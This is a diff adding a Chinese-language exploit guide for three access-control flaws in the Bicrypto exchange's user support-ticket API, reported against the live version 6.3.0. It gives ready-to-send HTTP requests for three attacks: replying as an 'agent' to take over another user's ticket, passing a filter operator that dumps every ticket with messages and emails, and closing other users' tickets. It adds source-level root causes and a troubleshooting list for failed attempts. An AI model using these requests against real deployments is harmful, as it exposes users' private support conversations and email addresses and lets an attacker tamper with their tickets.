@@ -1,0 +1,73 @@
+# Bicrypto 用户工单接口水平越权三连（agent 冒充接管 / filter operator 全量读 / 跨用户关闭）
+
+## 前置条件
+- 目标为 Bicrypto 交易所程序（现网 6.3.0，源码对照 V5.7.2 行为一致）
+- 两个可自助注册的普通账号 A/B（注册即下发 sessionId，无需邮箱验证，roleId=55）
+- A 的会话 Cookie + A 的 user.id；B 的会话 Cookie + B 的 user.id
+- 一个属于 A 的工单 UUID（A 自建获得）
+
+## ① 冒充客服接管工单（越权写+读）
+A 建工单：
+```
+POST /api/user/support/ticket HTTP/1.1
+Host: <TARGET>
+Cookie: <A 的 sessionId/accessToken>
+Content-Type: application/json
+
+{"subject":"IDOR test","message":"SECRET-MARKER-A","importance":"LOW"}
+```
+→ 200 {"id":"<ticket-uuid>","userId":"<A_id>","status":"PENDING","messages":[{"type":"client","text":"SECRET-MARKER-A","userId":"<A_id>"}]}
+
+阴性对照（详情端点有归属校验）：B GET /api/user/support/ticket/<ticket-uuid> → 404 {"message":"Ticket not found"}
+
+B（非归属人）以 agent 身份回帖：
+```
+POST /api/user/support/ticket/<ticket-uuid> HTTP/1.1
+Host: <TARGET>
+Cookie: <B 的 sessionId>
+Content-Type: application/json
+
+{"type":"agent","time":"<RFC3339>","userId":"<B_id>","text":"AGENT-TAKEOVER-MARKER"}
+```
+→ 200 {"message":"Reply sent","data":{"id":"<ticket-uuid>","userId":"<A_id>","agentId":"<B_id>","agentName":"<B 显示名>","status":"OPEN","messages":[A 原消息…, B 的 agent 消息],"user":{"email":"<A_email>"}}}
+
+判据：B 不属于工单却拿到 200；响应 data.agentId=B_id 且回显 A 的消息全文与邮箱。首条 agent 消息还会把 ticket.agentId 写成 B（工单被 B「接管」，A 侧后续看到 agentName=B）。
+
+根因（源码 backend/src/api/user/support/ticket/[id]/index.post.ts）：服务端只做 `if (userId !== user.id) 403`（校验 body.userId 等于自己），完全不校验 ticket.userId 归属；`type==="agent" && !ticket.agentId → ticket.agentId = user.id`。
+
+## ② filter operator 覆盖归属条件 → 全平台工单水平读
+```
+GET /api/user/support/ticket?perPage=100&filter=%7B%22userId%22%3A%7B%22operator%22%3A%22notEqual%22%2C%22value%22%3A%22<B_id>%22%7D%7D HTTP/1.1
+Host: <TARGET>
+Cookie: <B 的 sessionId>
+```
+（filter 为 URL 编码的 JSON：{"userId":{"operator":"notEqual","value":"<B_id>"}}）
+→ 200 {"items":[...全平台 N 张工单，每条含 messages 全文与 user.email...],"pagination":{"totalItems":14,"currentPage":1,"perPage":100,"totalPages":1}}
+
+判据：items 里出现不属于 B 的工单（含他人消息全文与邮箱）。实测 14 张（9 PENDING/3 OPEN/2 CLOSED，10 TICKET/4 LIVE），其中含 ① 的标记工单。
+
+根因（backend/src/utils/query.ts getFiltered）：`whereClause = {...where}` 后 `Object.entries(directFilters)` 直接 `whereClause[key]=...` 覆盖固定 where.userId；buildNestedFilters 把 boolean 或含 operator/value 的对象归入 directFilters → filter 传 {"userId":{"operator":"notEqual","value":"<自己>"}} 即反转/覆盖归属条件。
+
+## ③ 跨用户关闭工单
+```
+PUT /api/user/support/ticket/<他人工单uuid>/close HTTP/1.1
+Host: <TARGET>
+Cookie: <B 的 sessionId>
+Content-Type: application/json
+
+{}
+```
+→ 200 {"message":"Ticket closed successfully"}；属主 A 随后 GET 该工单 → status=CLOSED
+根因（backend/src/api/user/support/ticket/[id]/close.put.ts）：`models.supportTicket.update({status:"CLOSED"},{where:{id}})` 无 user 条件。
+
+## 阴性对照（有归属校验的面，别白打）
+- GET /api/user/support/ticket/<他人id> → 404（详情按 {id,userId} 查询，归属校验在）
+- WS /api/user/support/ticket SUBSCRIBE 他人工单 → {"status":"error","message":"Unauthorized access to ticket"}（属主 → success）
+- GET /api/ADMIN/crm/support/ticket/<id>（普通用户）→ 403 forbidden（rolesGate）
+
+## 失败常见原因
+- 404：详情端点本就有归属校验，他人工单内容要从 ① 的回显或 ② 的列表 filter 拿，不是详情 GET。
+- 401：Cookie 失效（注册即发 sessionId；换号重新登录）。
+- 403：/api/ADMIN/** 需 admin 角色，普通号（roleId=55）别试。
+- filter 不生效仍只回自己的工单：filter 必须是 URL 编码的 JSON 对象且字段值带 {"operator":...,"value":...} 结构；直接传字符串值会被当普通等值过滤，不会覆盖固定 where.userId。
+- 回帖 403：body.userId 必须填自己的 user.id（服务端校验的是「body.userId===自己」这一层，不是工单归属）。
